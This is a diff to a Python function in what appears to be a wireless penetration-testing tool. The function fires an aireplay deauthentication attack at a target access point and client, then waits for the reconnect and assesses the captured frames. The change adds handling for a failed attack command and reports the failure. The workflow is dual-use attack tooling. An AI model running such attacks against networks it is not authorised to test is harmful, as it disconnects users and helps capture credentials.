@@ -347,19 +347,41 @@ def run_engagement(engagement: ActiveEngagement, client: Optional[str] = None, *
 
     reader.request_focus(engagement, path=focus_path)
     fired = False
+    fire_failure = None
     try:
         if mode == "auto":
             argv = aireplay_argv(engagement.bssid, client, count, iface, fire_secs, broadcast)
             out("firing: %s" % " ".join(argv))
-            rc = (fire or _run_argv)(argv)
-            fired = True
-            out("attack finished (rc %s); dwelling %ss for the reconnect..." % (rc, int(dwell_s)))
+            try:
+                rc = (fire or _run_argv)(argv)
+            except OSError as exc:
+                rc = None
+                fire_failure = str(exc)
+            if rc != 0:
+                if fire_failure is None:
+                    fire_failure = "attack command exited with status %s" % rc
+                out("fire failed: %s; skipping dwell and assessment." % fire_failure)
+                report = {
+                    "engagement_id": engagement.engagement_id,
+                    "bssid": engagement.bssid,
+                    "channel": engagement.channel,
+                    "verdict": "fire-error",
+                    "fire_returncode": rc,
+                    "error": fire_failure,
+                }
+            else:
+                fired = True
+                out("attack command succeeded; dwelling %ss for the reconnect..." % int(dwell_s))
+                sleep(dwell_s)
+                report = reader.assess(engagement, frames_path=frames_path,
+                                       findings_path=findings_path)
         else:  # manual
             (prompt_fire or _prompt_manual_fire)(engagement, client, count, broadcast)
             fired = True
             out("dwelling %ss for the reconnect..." % int(dwell_s))
-        sleep(dwell_s)
-        report = reader.assess(engagement, frames_path=frames_path, findings_path=findings_path)
+            sleep(dwell_s)
+            report = reader.assess(engagement, frames_path=frames_path,
+                                   findings_path=findings_path)
     finally:
         reader.release_focus(focus_path)
 
@@ -368,7 +390,8 @@ def run_engagement(engagement: ActiveEngagement, client: Optional[str] = None, *
     record_path = write_record(record, record_dir)
     out(json.dumps(report, indent=2))
     out("verdict: %s  (recorded: %s)" % (report.get("verdict"), record_path))
-    return {"status": "done", "report": report, "record_path": record_path, "ssid": ssid}
+    status = "fire-failed" if fire_failure is not None else "done"
+    return {"status": status, "report": report, "record_path": record_path, "ssid": ssid}
 
 
 def _ask_confirm(prompt: str) -> bool:
